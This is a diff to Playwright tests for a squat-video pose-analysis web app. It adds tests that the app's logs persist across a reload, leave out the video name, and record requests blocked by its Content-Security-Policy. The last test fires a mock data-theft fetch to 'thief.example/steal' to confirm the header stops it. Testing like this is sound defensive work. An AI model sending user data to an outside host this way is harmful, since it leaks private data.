@@ -9,6 +9,7 @@ import { readFile } from 'node:fs/promises'
 import { join } from 'node:path'
 import { expect, type Page } from '@playwright/test'
 import { recordingFromJson } from '../src/engine/recording'
+import type { LogEntry } from '../src/log/logStore'
 import { test } from './coverage'
 
 /** One squat: 3 seconds at 30 frames per second, with the bottom at 1.5 seconds. */
@@ -61,6 +62,16 @@ const replay = (page: Page) =>
     watcher.disconnect()
     return { shown, time: video.currentTime }
   })
+
+/** Saves the logs with the button, and reads the file. */
+async function savedLogs(page: Page): Promise<LogEntry[]> {
+  const download = page.waitForEvent('download')
+  await page.getByRole('button', { name: 'Save logs' }).click()
+  const file = await download
+  expect(file.suggestedFilename()).toMatch(/^logs-.*\.ndjson$/)
+  const lines = (await readFile(await file.path(), 'utf8')).trim().split('\n')
+  return lines.map((line) => JSON.parse(line) as LogEntry)
+}
 
 /** An empty canvas holds only zeros, so any other number means something was drawn. */
 const isDrawn = (page: Page) =>
@@ -290,4 +301,52 @@ test.describe('says so when it cannot play a file', () => {
       await expect(analyseButton(page)).toBeDisabled()
     })
   }
+})
+
+test('logs what happened, through a refresh and without the name of the video', async ({
+  page,
+}) => {
+  await page.route('**/models/*', (route) => route.fulfill({ status: 404 }))
+  await startAnalysis(page, SQUAT, 'full')
+  await expect(page.getByRole('alert')).toBeVisible()
+  await page.reload()
+  await expect(analyseButton(page)).toBeEnabled()
+
+  const entries = await savedLogs(page)
+  expect(entries.map(({ event }) => event)).toEqual([
+    'page opened',
+    'video chosen',
+    'video opened',
+    'analysis started',
+    'analysis failed',
+    'page opened',
+    'video restored',
+    'video opened',
+  ])
+  const failure = entries[4]
+  expect(failure.level).toBe('error')
+  expect(failure.details).toEqual({ model: 'full', fps: 30, view: 'side' })
+  expect(failure.error?.message).toContain('Model file not found')
+  // It happened in the worker, and the logs still know where.
+  expect(failure.error?.stack).toContain('pose.worker')
+  expect(new Set(entries.map(({ session }) => session)).size, 'one session per visit').toBe(2)
+  expect(JSON.stringify(entries)).not.toContain('drawn-squat')
+})
+
+test('logs what the security header stops', async ({ page }) => {
+  // The header of the live site, for the part that says where the app may connect to.
+  await page.route('**/*', async (route) => {
+    const response = await route.fetch()
+    const headers = { ...response.headers(), 'content-security-policy': "connect-src 'self'" }
+    await route.fulfill({ response, headers })
+  })
+  await page.goto('/')
+  await page.evaluate(() => fetch('https://thief.example/steal?joints=1').catch(() => {}))
+  await expect
+    .poll(async () => (await savedLogs(page)).at(-1))
+    .toMatchObject({
+      level: 'warn',
+      event: 'blocked by the security header',
+      details: { rule: 'connect-src', blocked: 'https://thief.example/steal' },
+    })
 })
